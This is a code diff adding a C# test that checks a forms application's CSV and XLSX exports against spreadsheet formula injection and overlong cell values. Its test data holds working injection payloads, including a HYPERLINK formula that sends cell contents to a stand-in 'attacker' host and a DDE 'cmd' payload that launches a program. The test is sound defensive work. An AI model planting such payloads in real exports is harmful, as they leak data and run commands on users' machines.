@@ -369,6 +369,34 @@ public class FormsHardeningTests(TestApp app) : IClassFixture<TestApp>
     }
 
     [DbFact]
+    public async Task ExportsAreSafeToOpen()
+    {
+        var admin = await Admin();
+        var ws = await FormsKit.Workspace(admin, "exports-safe");
+        var formId = await FormsKit.Form(admin, ws, "notes-e", """
+            {"components":[{"type":"text","key":"title","label":"عنوان"},{"type":"textarea","key":"body","label":"متن"},{"type":"number","key":"n","label":"عدد"}]}
+            """);
+        const string payload = "=HYPERLINK(\"http://attacker/?d=\"&C2,\"جزئیات\")";
+        await FormsKit.Create(admin, formId, new { title = payload, body = "+cmd|' /C calc'!A0", n = -5 });
+        await FormsKit.Create(admin, formId, new { title = "@SUM(1)", body = new string('ب', 40_000), n = 7 });
+
+        // CSV: cells that a spreadsheet would run as formulas are written as text; numbers stay numbers
+        var csv = System.Text.Encoding.UTF8.GetString(await (await admin.GetAsync($"/api/forms/{formId}/export?format=csv")).Content.ReadAsByteArrayAsync());
+        Assert.Contains("\"'=HYPERLINK(\"\"http://attacker/?d=\"\"&C2,\"\"جزئیات\"\")\"", csv);
+        Assert.Contains("'+cmd|' /C calc'!A0", csv);
+        Assert.Contains("'@SUM(1)", csv);
+        Assert.Contains(",-5", csv);
+        Assert.DoesNotContain(",=", csv);
+
+        // XLSX: a value longer than a cell can hold no longer fails the whole export
+        var xlsx = await admin.GetAsync($"/api/forms/{formId}/export");
+        Assert.Equal(200, (int)xlsx.StatusCode);
+        using var wb = new ClosedXML.Excel.XLWorkbook(new MemoryStream(await xlsx.Content.ReadAsByteArrayAsync()));
+        var longest = wb.Worksheets.First().CellsUsed().Max(c => c.GetString().Length);
+        Assert.Equal(32_767, longest);
+    }
+
+    [DbFact]
     public async Task ImportDryRunsTakeNoNumbers()
     {
         var admin = await Admin();
